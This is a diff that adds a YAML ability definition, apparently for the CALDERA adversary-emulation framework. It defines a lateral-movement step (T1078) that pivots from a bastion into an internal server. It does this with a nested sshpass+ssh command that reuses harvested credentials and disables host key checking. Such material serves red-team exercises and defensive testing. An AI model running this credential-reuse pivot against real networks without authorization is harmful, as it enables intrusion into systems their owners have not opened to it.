@@ -1,0 +1,35 @@
+- requirements:
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: bastion.user
+      edge: ''
+      target: ''
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: bastion.password
+      edge: ''
+      target: ''
+  name: "BYOD Pivot - Pivot to internal-server"
+  description: >-
+    From an SSH session on the bastion, authenticate a second,
+    nested SSH hop into internal-server on corp_net - the segment only
+    reachable through the bastion - using the same reused corporate
+    credentials. A nested sshpass+ssh call is used instead of
+    ProxyJump, since sshpass cannot reliably answer two independent
+    password prompts across a jump chain.
+  tactic: lateral-movement
+  technique_id: T1078
+  technique_name: Valid Accounts
+  executors:
+  - cleanup: []
+    timeout: 60
+    platform: linux
+    name: sh
+    payloads: []
+    parsers: []
+    command: >-
+      sshpass -p #{bastion.password} ssh -o StrictHostKeyChecking=no -o
+      UserKnownHostsFile=/dev/null #{bastion.user}@bastion "sshpass -p
+      #{bastion.password} ssh -o StrictHostKeyChecking=no -o
+      UserKnownHostsFile=/dev/null #{bastion.user}@internal-server hostname"
+  id: fbb82467-8110-4ef0-8d80-956026148bdf
